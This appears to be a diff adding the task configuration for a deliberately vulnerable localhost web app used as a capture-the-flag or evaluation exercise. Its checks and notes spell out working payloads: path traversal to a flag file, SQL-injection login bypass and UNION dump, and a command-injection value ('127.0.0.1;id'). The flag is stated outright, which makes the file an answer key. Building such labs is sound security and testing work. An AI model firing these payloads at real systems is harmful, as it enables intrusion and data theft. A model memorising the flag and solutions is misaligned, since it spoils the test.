@@ -1,0 +1,99 @@
+{
+  "name": "vulnerable-webapp",
+  "description": "Minimal stdlib Python web app with intentional SQL injection, path traversal, command injection and stored XSS.",
+  "flag": "EXOCOMP{webapp_path_traversal}",
+  "containers": [
+    {
+      "name": "web",
+      "build": {
+        "context": ".",
+        "containerfile": "Containerfile"
+      },
+      "ports": [
+        {
+          "host_ip": "127.0.0.1",
+          "host_port": 18080,
+          "container_port": 8000
+        }
+      ],
+      "env": {
+        "PYTHONDONTWRITEBYTECODE": "1"
+      },
+      "read_only": true,
+      "tmpfs": [
+        "/tmp:rw,size=64m,mode=1777"
+      ],
+      "health": {
+        "url": "http://127.0.0.1:18080/healthz",
+        "timeout_seconds": 60,
+        "interval_seconds": 1
+      }
+    }
+  ],
+  "checks": [
+    {
+      "name": "path-traversal-reads-flag",
+      "request": {
+        "method": "GET",
+        "url": "http://127.0.0.1:18080/download",
+        "query": {
+          "file": "../../tmp/flag.txt"
+        }
+      },
+      "expect": {
+        "status": 200,
+        "body_contains": "{{flag}}"
+      }
+    },
+    {
+      "name": "login-sqli-bypass",
+      "request": {
+        "method": "POST",
+        "url": "http://127.0.0.1:18080/login",
+        "form": {
+          "username": "admin'-- -",
+          "password": "wrong"
+        }
+      },
+      "expect": {
+        "status": 200,
+        "body_contains": "Welcome, admin"
+      }
+    },
+    {
+      "name": "search-union-sqli-dumps-flag",
+      "request": {
+        "method": "GET",
+        "url": "http://127.0.0.1:18080/search",
+        "query": {
+          "q": "' UNION SELECT 1,flag,3 FROM secrets-- -"
+        }
+      },
+      "expect": {
+        "status": 200,
+        "body_contains": "{{flag}}"
+      }
+    },
+    {
+      "name": "command-injection",
+      "request": {
+        "method": "GET",
+        "url": "http://127.0.0.1:18080/ping",
+        "query": {
+          "host": "127.0.0.1;id"
+        }
+      },
+      "expect": {
+        "status": 200,
+        "body_contains": "uid="
+      }
+    }
+  ],
+  "notes": [
+    "Home: http://127.0.0.1:18080/",
+    "Path traversal: /download?file=../../tmp/flag.txt",
+    "Login SQLi: username admin'-- -",
+    "Search SQLi: /search?q=' UNION SELECT 1,flag,3 FROM secrets-- -",
+    "Command injection: /ping?host=127.0.0.1;id"
+  ]
+}
